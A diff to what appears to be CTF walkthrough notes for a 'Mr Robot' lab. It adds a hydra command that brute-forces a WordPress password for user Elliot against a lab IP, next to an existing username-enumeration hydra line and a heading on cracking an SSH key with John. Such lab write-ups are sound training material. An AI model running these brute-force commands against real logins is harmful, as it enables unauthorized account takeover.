@@ -13,6 +13,10 @@
 * hydra -L fsocity.dic -p pencer 10.10.187.193 http-post-form "/wp-login/:log=^USER^&pwd=^PASS^&wp submit=Log+In&redirect_to=http%3A%2F%2F10.10.187.193%2Fwp-admin%2F&testcookie=1:F=Invalid username"
 
 
+**Get Password**
+* hydra -l Elliot -P fsocity.dic 10.10.187.193 http-post-form "/wp-login/:log=^USER^&pwd=^PASS^&wp-submit=Log+In&redirect_to=http%3A%2F%2F10.10.187.193%2Fwp-admin%2F&testcookie=1:S=302"
+
+
 ### Find SSH Keyphrase with John
 
 First we’ll need to convert the ssh key using ssh2john with this command
